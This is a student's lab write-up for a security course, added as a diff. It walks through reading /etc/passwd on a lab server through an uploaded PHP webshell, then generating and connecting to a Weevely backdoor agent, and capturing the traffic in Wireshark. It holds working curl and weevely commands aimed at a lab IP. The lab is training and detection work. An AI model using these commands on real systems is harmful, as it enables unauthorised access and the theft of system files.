@@ -1,0 +1,36 @@
+# Lab 8.1 - Weevely
+
+* Note: created a week8 folder
+
+*💡Webshells like simple-backdoor.php are effective but are not terribly stealthy.  Basic IDS/IPS systems will be able to detect "shell-like" behavior by seeing content that looks like commands, prompts and sensitive files like /etc/passwd.
+
+## Wireshark Capture of traditional webshell
+* Target pippin with a traditional webshell (one without encryption or obfuscation).  Capture a dump of /etc/passwd using Wireshark on your wg0 interface.
+
+### Deliverable 1. Provide a screenshot that shows the relevant tcp stream similar to the one below.  Create a capture filter on port 80 when you do so.
+* open terminal
+```
+curl 'http://10.0.5.25/upload/simple-backdoor.php?cmd=cat+/etc/passwd'
+```
+<img width="703" alt="Deliverable 7a" src="https://user-images.githubusercontent.com/60114072/199260595-5e2f4c24-a0fc-4f34-8e45-506de0a7cb57.png">
+* Open wireshark
+  * select wg0 and capture using port 80, start the packet capture
+  * Go back to terminal and rerun the curl command ```curl 'http://10.0.5.25/upload/simple-backdoor.php?cmd=cat+/etc/passwd'```
+  * go to the filter bar and type ```tcp.stream eq 0```
+<img width="1191" alt="Deliverable 7b" src="https://user-images.githubusercontent.com/60114072/199262811-c61746f9-9b83-4f35-977c-8620dca1d6d6.png">
+  * Right click on the packet above, select follow, select tcp stream
+* Deliverable 1: 
+<img width="804" alt="Deliverable 7" src="https://user-images.githubusercontent.com/60114072/199263181-a4b2eaf4-20c9-4879-85d1-28ed1e5dfb61.png">
+
+### Deliverable 2.  Investigate weevely (a tool in kali).  Create a php agent that is uniquely named, upload the agent to pippin and carry on a session similar to the one shown in the screenshot.  Provide a screenshot of your session
+* To generate a weevely agent: weevely generate [password] [path for agent to be saved]
+```
+weevely generate pass /home/champuser/week8/weevelyBackdoor.php
+weevely http://10.0.5.25/upload/weevelyBackdoor.php pass
+```
+Deliverable 3.  Provide a screenshot similar to the one below that displays the encoded tcp stream from a weevely dump of /etc/passwd.  Make sure to use a capture filter of port 80, to limit traffic.
+
+Deliverable 4.  Tech Journal
+Provide a link to your usage documentation on weevely and make sure to include reflections on this assignment.
+
+
